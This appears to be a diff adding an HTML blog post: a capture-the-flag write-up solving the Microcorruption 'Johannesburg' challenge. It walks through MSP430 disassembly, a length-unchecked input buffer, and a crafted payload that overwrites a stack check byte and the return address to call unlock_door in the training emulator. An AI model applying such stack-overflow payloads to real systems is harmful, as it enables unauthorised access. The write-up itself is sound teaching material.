@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html lang="en" prefix="og: http://ogp.me/ns#">
+<head>
+  <meta charset="UTF-8" />
+  <title>Writeups of some Microcorruption CTF challenges | maxmcl.bitbucket.io</title>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Source+Sans+Pro:400,400i,600,600i%7CSource+Code+Pro:400,400i,600" />
+  <link rel="stylesheet" href="https://maxmcl.bitbucket.io/static/m-dark.compiled.css" />
+  <link rel="icon" href="https://maxmcl.bitbucket.io/static/favicon.ico" type="image/x-ico" />
+  <link rel="canonical" href="https://maxmcl.bitbucket.io/blog/microcorruption/" />
+  <link href="https://maxmcl.bitbucket.io/feeds/all.atom.xml" type="application/atom+xml" rel="alternate" title="maxmcl.bitbucket.io" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="theme-color" content="#22272e" />
+  <meta property="og:site_name" content="maxmcl.bitbucket.io" />
+  <meta property="og:title" content="Writeups of some Microcorruption CTF challenges" />
+  <meta name="twitter:title" content="Writeups of some Microcorruption CTF challenges" />
+  <meta property="og:url" content="https://maxmcl.bitbucket.io/blog/microcorruption/" />
+  <meta property="og:description" content="Writeups of the challenges" />
+  <meta name="twitter:description" content="Writeups of the challenges" />
+  <meta property="og:image" content="https://maxmcl.bitbucket.io/static/map.png" />
+  <meta name="twitter:image" content="https://maxmcl.bitbucket.io/static/map.png" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta property="og:type" content="article" />
+</head>
+<body>
+<header><nav id="navigation" class="m-navbar-cover">
+  <div class="m-container">
+    <div class="m-row">
+      <a href="https://maxmcl.bitbucket.io/" id="m-navbar-brand" class="m-col-t-9 m-col-m-none m-left-m"><img src="https://maxmcl.bitbucket.io/static/favicon.ico" alt="" />maxmcl.bitbucket.io</a>
+      <a id="m-navbar-show" href="#navigation" title="Show navigation" class="m-col-t-3 m-hide-m m-text-right"></a>
+      <a id="m-navbar-hide" href="#" title="Hide navigation" class="m-col-t-3 m-hide-m m-text-right"></a>
+      <div id="m-navbar-collapse" class="m-col-t-12 m-show-m m-col-m-none m-right-m">
+        <div class="m-row">
+          <ol class="m-col-t-12 m-col-m-none">
+            <li><a href="https://maxmcl.bitbucket.io/">Blog</a></li>
+            <li><a href="https://maxmcl.bitbucket.io/contact/">Contact</a></li>
+          </ol>
+        </div>
+      </div>
+    </div>
+  </div>
+</nav></header>
+<main>
+  <article id="m-jumbo">
+    <header>
+      <div id="m-jumbo-image" style="background-image: url('https://maxmcl.bitbucket.io/static/map.png');">
+        <div id="m-jumbo-cover">
+          <div class="m-container">
+            <div class="m-row">
+              <div class="m-col-t-6 m-col-s-5 m-push-s-1 m-text-left">Fri 08 April 2022</div>
+              <div class="m-col-t-6 m-col-s-5 m-push-s-1 m-text-right"><a href="https://maxmcl.bitbucket.io/author/maxmcl/">maxmcl</a></div>
+            </div>
+            <div class="m-row">
+              <div class="m-col-t-12 m-col-s-10 m-push-s-1 m-col-m-8 m-push-m-2">
+                <h1><a href="https://maxmcl.bitbucket.io/blog/microcorruption/" rel="bookmark" title="Permalink to Writeups of some Microcorruption CTF challenges">Writeups of some Microcorruption CTF challenges</a></h1>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </header>
+    <div class="m-container m-container-inflatable">
+      <div class="m-row">
+        <div class="m-col-m-10 m-push-m-1 m-nopady">
+<!-- content -->
+<p>Writeups of some of the <a href="https://microcorruption.com/">Microcorruption CTF challenges</a>.</p>
+<aside class="contents" id="contents">
+<h3>Contents</h3>
+<ul>
+<li><a href="#johannesburg" id="id1">Johannesburg</a></li>
+</ul>
+</aside>
+<p></p>
+<section id="johannesburg">
+<h2><a href="#johannesburg">Johannesburg</a></h2>
+<p>Fun fact, this is a city in South Africa. Would never have guessed given the name.</p>
+<p>This challenge closely ressembles <cite>Cusco</cite>, but with an extra twist.</p>
+<p>Like in the previous challenges, we have a <cite>main</cite> that simply calls the <cite>login</cite> function:</p>
+<pre class="m-code">452c &lt;login&gt;
+452c:  3150 eeff      add     #0xffee, sp
+4530:  f140 e600 1100 mov.b   #0xe6, 0x11(sp)
+4536:  3f40 7c44      mov     #0x447c &quot;Enter the password to continue.&quot;, r15
+453a:  b012 f845      call    #0x45f8 &lt;puts&gt;
+453e:  3f40 9c44      mov     #0x449c &quot;Remember: passwords are between 8 and 16 characters.&quot;, r15
+4542:  b012 f845      call    #0x45f8 &lt;puts&gt;
+4546:  3e40 3f00      mov     #0x3f, r14
+454a:  3f40 0024      mov     #0x2400, r15
+454e:  b012 e845      call    #0x45e8 &lt;getsn&gt;
+4552:  3e40 0024      mov     #0x2400, r14
+4556:  0f41           mov     sp, r15
+4558:  b012 2446      call    #0x4624 &lt;strcpy&gt;
+455c:  0f41           mov     sp, r15
+455e:  b012 5244      call    #0x4452 &lt;test_password_valid&gt;
+4562:  0f93           tst     r15
+4564:  0524           jz      #0x4570 &lt;login+0x44&gt;
+4566:  b012 4644      call    #0x4446 &lt;unlock_door&gt;
+456a:  3f40 d144      mov     #0x44d1 &quot;Access granted.&quot;, r15
+456e:  023c           jmp     #0x4574 &lt;login+0x48&gt;
+4570:  3f40 e144      mov     #0x44e1 &quot;That password is not correct.&quot;, r15
+4574:  b012 f845      call    #0x45f8 &lt;puts&gt;
+4578:  f190 e600 1100 cmp.b   #0xe6, 0x11(sp)
+457e:  0624           jeq     #0x458c &lt;login+0x60&gt;
+4580:  3f40 ff44      mov     #0x44ff &quot;Invalid Password Length: password too long.&quot;, r15
+4584:  b012 f845      call    #0x45f8 &lt;puts&gt;
+4588:  3040 3c44      br      #0x443c &lt;__stop_progExec__&gt;
+458c:  3150 1200      add     #0x12, sp
+4590:  3041           ret</pre>
+<p>The new additions are</p>
+<ul>
+<li>a <cite>strcpy</cite> call on <cite>0x4558</cite></li>
+<li>an extra <cite>br</cite> instruction on <cite>0x4588</cite> that directly terminates the program</li>
+<li>a <cite>cmp.b</cite> instruction that compares byte 11 from the stack pointer to <cite>0xe6</cite></li>
+</ul>
+<p>The winning condition still seems to be to make <cite>r15</cite> non zero after the call to
+<cite>test_password_valid</cite> returns. That being said, we still do not have access to
+the code that validates the password (provided by an hardware <cite>interrupt</cite> call),
+so it seem likely we must <cite>smash the stack</cite> like in <cite>Cusco</cite>.</p>
+<p>The buffer overflow vulnerability is still present, as 63 bytes (as opposed to
+the supposedly 16 bytes length maximum mentioned in the challenge) are allocated in
+register 14 on <cite>0x4546</cite> as input argument to the <cite>getsn</cite> function that loads our
+input.</p>
+<p>Using Python, we can craft a simple <cite>pattern</cite> payload to get a better sense of
+what we might be able to overflow:</p>
+<pre class="m-code"><span class="o">&gt;&gt;&gt;</span> <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;&quot;</span><span class="o">.</span><span class="n">join</span><span class="p">([</span><span class="sa">f</span><span class="s2">&quot;</span><span class="si">{</span><span class="n">x</span><span class="si">}{</span><span class="s1">&#39;Z&#39;</span><span class="o">*</span><span class="mi">3</span><span class="si">}</span><span class="s2">&quot;</span> <span class="k">for</span> <span class="n">x</span> <span class="ow">in</span> <span class="n">string</span><span class="o">.</span><span class="n">ascii_lowercase</span><span class="p">]))</span>
+<span class="o">&gt;&gt;&gt;</span> <span class="s1">&#39;aZZZbZZZcZZZdZZZeZZZfZZZgZZZhZZZiZZZjZZZkZZZlZZZmZZZnZZZoZZZpZZZqZZZrZZZsZZZtZZZuZZZvZZZwZZZxZZZyZZZzZZZ&#39;</span></pre>
+<p>Setting a breakpoint on <cite>0x4562</cite>, we can check to see what happens with <cite>r15</cite> after
+we provided this input. Unfortunately it is 0, which means the jump on <cite>0x4564</cite>
+will take us to <cite>0x4570</cite>, where we can notice the first interesting thing:</p>
+<pre class="m-code">&gt; r sp+11
+   43fd:   5a5a 5a66 5a5a 5a67  ZZZfZZZg
+   4405:   5a5a 5a68 5a5a 5a69  ZZZhZZZi
+   440d:   5a5a 5a6a 5a5a 5a6b  ZZZjZZZk
+   4415:   5a5a 5a6c 5a5a 5a6d  ZZZlZZZm</pre>
+<p>Reading the 11th byte from the stack pointer, we are actually within our payload,
+which overflowed the memory allocated for the frame on the stack. This means
+that we can now replace the the 17th offset from our payload (1 byte after <cite>e</cite>)
+by <cite>0xe6</cite> to pass the check on <cite>0x4578</cite>. This actually lets us jump to
+<cite>0x458c</cite>, where we read one byte after the location we just read, meaning we
+also have control over it. We can finally put the return address to the function
+that unlocks the lock right at that offset to complete the challenge:</p>
+<pre class="m-code">4566:  b012 4644      call    #0x4446 &lt;unlock_door&gt;</pre>
+<p>which is <cite>0x4446</cite>. Minding the endianness, we can craft the following payload:</p>
+<pre class="m-code"><span class="o">&gt;&gt;&gt;</span> <span class="nb">print</span><span class="p">(</span><span class="nb">bytearray</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">17</span> <span class="o">+</span> <span class="nb">bytearray</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="s2">&quot;e64446&quot;</span><span class="p">))</span><span class="o">.</span><span class="n">hex</span><span class="p">())</span>
+<span class="o">&gt;&gt;&gt;</span> <span class="mf">4141414141414141414141414141414141e64446</span></pre>
+<p>And we see the confirmation of success</p>
+<pre>Our operatives are entering the building.
+Go back to the world map to see what new warehouses they find.
+The CPU completed in 6311 cycles.</pre>
+</section>
+<!-- /content -->
+        </div>
+      </div>
+    </div>
+    <footer class="m-container">
+      <div class="m-row">
+        <div class="m-col-m-10 m-push-m-1 m-nopadb">
+          <p>Tags: <a href="https://maxmcl.bitbucket.io/tag/ctf/">CTF</a>, <a href="https://maxmcl.bitbucket.io/tag/assembly/">assembly</a>, <a href="https://maxmcl.bitbucket.io/tag/low-level/">low level</a>.</p>
+        </div>
+      </div>
+    </footer>
+  </article>
+</main>
+</body>
+</html>
